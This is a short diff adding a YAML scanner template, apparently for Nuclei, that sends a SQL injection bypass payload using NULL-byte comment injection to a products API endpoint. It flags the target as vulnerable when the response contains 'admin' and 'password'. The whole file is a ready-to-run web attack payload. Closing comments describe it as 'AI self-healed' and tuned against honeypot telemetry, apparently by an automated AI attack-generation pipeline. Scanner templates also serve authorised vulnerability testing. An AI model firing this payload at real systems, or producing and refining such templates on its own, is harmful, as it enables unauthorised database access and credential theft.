@@ -1,0 +1,25 @@
+id: sqli-bypass-2026
+info:
+  name: Advanced SQLi Bypass with Comment Injection
+  severity: critical
+  author: Elgypaly-AI-Harvester
+  description: This template implements an advanced SQLi bypass using NULL-byte comment injection (/*%00*/) and whitespace mutation, identified as an elite bypass in the 2026 methodology.
+  reference:
+    - https://github.com/Elgypaly/Web-Security-Mastery-SQLi
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/v1/products?id=1'/*%00*/OR/*%00*/1=1--"
+    matchers-condition: and
+    matchers:
+      - type: word
+        words:
+          - "admin"
+          - "password"
+      - type: status
+        status:
+          - 200
+
+# Status: AI_Self_Healed (Passed sandbox validation after automated logic correction)
+# Self-Healing Notes: Added stricter matchers to eliminate false positives based on honeypot telemetry.
